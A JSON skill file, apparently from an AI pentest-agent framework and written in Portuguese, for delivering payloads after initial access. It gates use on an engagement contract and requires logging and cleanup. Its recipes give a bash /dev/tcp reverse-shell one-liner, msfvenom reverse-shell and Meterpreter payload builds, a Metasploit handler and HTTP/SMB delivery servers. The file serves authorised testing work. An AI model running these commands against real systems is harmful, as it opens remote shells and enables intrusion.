@@ -1,0 +1,112 @@
+{
+  "skill": "payload-delivery",
+  "group": "operations",
+  "routed_by": "artifact",
+  "signals": [],
+  "tier": "padrao",
+  "phase": "pos-acesso",
+  "gates": [
+    {
+      "contract_field": "Técnicas permitidas",
+      "applies_when": "sempre; gerar e entregar payload",
+      "on_missing": "Pare: não se gera nem se entrega payload; volte a `engagement-recon`"
+    },
+    {
+      "contract_field": "Persistência e modificações",
+      "applies_when": "Para gravar o artefato no host (passo 7)",
+      "on_missing": "Pare: não se gera nem se entrega payload; volte a `engagement-recon`"
+    },
+    {
+      "contract_field": "Provas OOB e cloud",
+      "applies_when": "Para o listener (IP e porta da máquina de ataque)",
+      "on_missing": "Sem rota: `pivoting-tunneling`. Sem aprovação: pergunte"
+    }
+  ],
+  "recipes": [
+    {
+      "name": "Listener e shell de uma linha",
+      "when": "Passo 6; vetor com interpretador",
+      "cmd": "# listener\nnc -lvnp <porta>\n# no alvo, pelo vetor (Linux com bash)\nbash -c 'bash -i >& /dev/tcp/<ip>/<porta> 0>&1'",
+      "rate_param": "",
+      "produces": "Callback de shell sem artefato"
+    },
+    {
+      "name": "Gerar artefato (msfvenom)",
+      "when": "Passo 5; vetor exige arquivo",
+      "cmd": "# Linux, shell stageless: fala com nc\nmsfvenom -p linux/x64/shell_reverse_tcp LHOST=<ip> LPORT=<porta> -f elf -o p.elf\n# Linux, Meterpreter stageless\nmsfvenom -p linux/x64/meterpreter_reverse_tcp LHOST=<ip> LPORT=<porta> -f elf -o p.elf\n# Windows, shell stageless\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=<ip> LPORT=<porta> -f exe -o p.exe\n# Windows, Meterpreter stageless sobre HTTPS\nmsfvenom -p windows/x64/meterpreter_reverse_https LHOST=<ip> LPORT=<porta> -f exe -o p.exe\n# Staged (só quando o tamanho importa): note a barra no nome\nmsfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ip> LPORT=<porta> -f exe -o p.exe\n# Shellcode para carregador próprio\nmsfvenom -p windows/x64/shell_reverse_tcp LHOST=<ip> LPORT=<porta> -f raw -o sc.bin",
+      "rate_param": "",
+      "produces": "Payload elf, exe, dll ou raw"
+    },
+    {
+      "name": "Subir o handler (multi/handler)",
+      "when": "Passo 6",
+      "cmd": "# Linux\nmsfconsole -q -x \"use exploit/multi/handler; set payload linux/x64/meterpreter_reverse_tcp; \\\n  set LHOST <ip>; set LPORT <porta>; run\"\n# Windows\nmsfconsole -q -x \"use exploit/multi/handler; set payload windows/x64/meterpreter_reverse_https; \\\n  set LHOST <ip>; set LPORT <porta>; run\"\n# Shell stageless\nnc -lvnp <porta>",
+      "rate_param": "",
+      "produces": "Handler com o mesmo payload, LHOST e LPORT"
+    },
+    {
+      "name": "Servidor de entrega",
+      "when": "Passo 7",
+      "cmd": "# servir, só na interface do engajamento e só durante a entrega\npython3 -m http.server <porta-http> --bind <ip>\n# alternativa SMB (sem -ip escuta em todas as interfaces; -ip `não verificado`)\nimpacket-smbserver share . -smb2support -ip <ip>",
+      "rate_param": "",
+      "produces": "Artefato servido só na interface do engajamento"
+    },
+    {
+      "name": "Estabilizar a sessão (PTY)",
+      "when": "Passo 10; após o callback",
+      "cmd": "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'    # no alvo\n# Ctrl-Z, depois na máquina de ataque:\nstty raw -echo; fg",
+      "rate_param": "",
+      "produces": "Shell interativo estável"
+    }
+  ],
+  "finding": {
+    "emits": false,
+    "reviewer_requires": "Não emite achado próprio: entrega a sessão. A prova de sessão é o handler recebendo a conexão com um comando rodando no contexto esperado (usuário, host, privilégio), com hash do artefato, payload, LHOST/LPORT, método de entrega, caminho no alvo e horário no `log.md`. Bloqueio por controle (AV apagou, egress negou) é resultado registrado. Artefato removido e conferido, servidor de entrega encerrado, handler encerrado ou entregue aberto e anotado."
+  },
+  "exit": "O `log.md` tem hash do artefato, payload e formato, LHOST/LPORT, método de entrega, caminho no alvo, horário e o veredito com estado; o servidor de entrega foi encerrado; o handler foi encerrado ou entregue aberto e anotado; o artefato foi removido do alvo e a remoção conferida, permanência registrada com motivo e prazo. Pedido parcial: basta o plano (perfil, payload, estágio, transporte, limpeza) registrado como planejado, sem linha de alteração aberta. Saia antes no fim da janela, em instabilidade do alvo ou quando a sessão já provou o que o contrato pede.",
+  "next": [
+    {
+      "when": "Sessão obtida",
+      "skill": "post-exploitation"
+    },
+    {
+      "when": "Sessão de usuário comum em Linux e a pergunta é elevar",
+      "skill": "privesc-linux"
+    },
+    {
+      "when": "Sessão de usuário comum em Windows e a pergunta é elevar",
+      "skill": "privesc-windows"
+    },
+    {
+      "when": "Sem callback por falta de rota",
+      "skill": "pivoting-tunneling"
+    },
+    {
+      "when": "Bloqueado por controle, sem alternativa no escopo",
+      "skill": "report-retest"
+    },
+    {
+      "when": "O vetor deixou de executar ou nunca executou",
+      "skill": "web-exploitation"
+    },
+    {
+      "when": "Trabalho travado",
+      "skill": "progression"
+    }
+  ],
+  "manual": {
+    "path": "SKILL.md",
+    "sections": [
+      "Quando usar e quando não usar",
+      "Entrada exigida",
+      "Fluxo de decisão",
+      "Regras e limites",
+      "Procedimento: o que decide",
+      "Critério de saída",
+      "Próxima skill",
+      "Recursos",
+      "Referências"
+    ]
+  },
+  "sha256_skill": "f975b0b7608ac1244b5b2ef7d6601804a19d147ce13cf1d39592ea9b818b45eb"
+}
